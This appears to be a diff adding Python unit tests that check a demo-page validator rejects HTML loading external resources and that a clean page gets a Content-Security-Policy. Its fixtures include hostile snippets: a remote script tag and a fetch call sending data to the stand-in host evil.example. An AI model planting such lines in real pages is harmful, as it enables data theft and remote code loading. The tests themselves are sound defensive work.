@@ -190,5 +190,33 @@ class AgentWithWorkspaceWiring(unittest.TestCase):
         self.assertIn("hi", out)
 
 
+class DemoPageOriginTests(unittest.TestCase):
+    def test_demo_page_refuses_external_origins(self):
+        from agl.platform import task_report
+        hostile_pages = (
+            "<html><body><button>dark</button><script src='https://evil.example/x.js'></script></body></html>",
+            "<html><body><button>dark</button><script>fetch('http://evil.example/steal')</script></body></html>",
+            "<html><body><button>dark</button><img src='//evil.example/pixel.png'></body></html>",
+            "<html><head><style>@import url('https://evil.example/a.css');</style></head><body>dark</body></html>",
+        )
+        with tempfile.TemporaryDirectory() as td:
+            for idx, html in enumerate(hostile_pages):
+                p = Path(td) / f"bad{idx}.html"
+                p.write_text(html, encoding="utf-8")
+                self.assertFalse(task_report.demo_page_ok(str(p)), f"hostile page {idx} should be refused")
+
+    def test_demo_page_allows_inline_and_adds_csp(self):
+        from agl.platform import task_report
+        good = "<!doctype html><html><head><title>Demo</title></head><body><button>dark</button></body></html>"
+        with tempfile.TemporaryDirectory() as td:
+            p = Path(td) / "index.html"
+            p.write_text(good, encoding="utf-8")
+            self.assertTrue(task_report.demo_page_ok(str(p)))
+            task_report.ensure_demo_csp(str(p))
+            updated = p.read_text(encoding="utf-8")
+            self.assertIn("Content-Security-Policy", updated)
+            self.assertIn("default-src 'none'", updated)
+
+
 if __name__ == "__main__":
     unittest.main()
